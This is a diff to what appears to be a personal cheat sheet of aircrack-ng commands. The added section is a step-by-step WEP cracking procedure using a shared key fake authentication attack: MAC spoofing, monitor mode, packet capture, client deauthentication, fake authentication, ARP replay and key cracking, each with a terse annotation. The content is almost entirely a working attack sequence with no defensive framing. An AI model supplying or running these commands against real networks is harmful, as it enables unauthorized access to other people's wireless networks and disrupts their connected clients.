@@ -119,3 +119,25 @@ aireplay-ng -2 -r inject.cap mon0 : injecting data in the network
 
 aircrack-ng -0 test.cap
 
+# Cracking WEP with Clients  ( Shared Key Fake Authentication Attack ) [SKA]
+
+macchanger -s mon0 : our mac address
+
+airmon-ng
+
+airmon-ng check kill
+
+airmon-ng start wlan0 3
+
+airodump-ng -c 3 --bssid <mac-address> -w clearcap mon0 : captuure data packet
+
+aireplay-ng -0 1 -a <bssid> -c <client mac address> mon0 : deauth with 1 packet
+
+aireplay-ng -1 60 -e <essid> -a <bssid> -y replay.xor -h <my mac address> mon0 : fake authentication attack start with this
+
+aireplay-ng -3 -b <bssid> -h <my mac address> mon0
+
+aireplay-ng -0 1 -a <bssid> -c <client mac address> mon0 : deauth with 1 packet
+
+aircrack-ng -0 -z -n 64 <filename> : crack the IV key
+
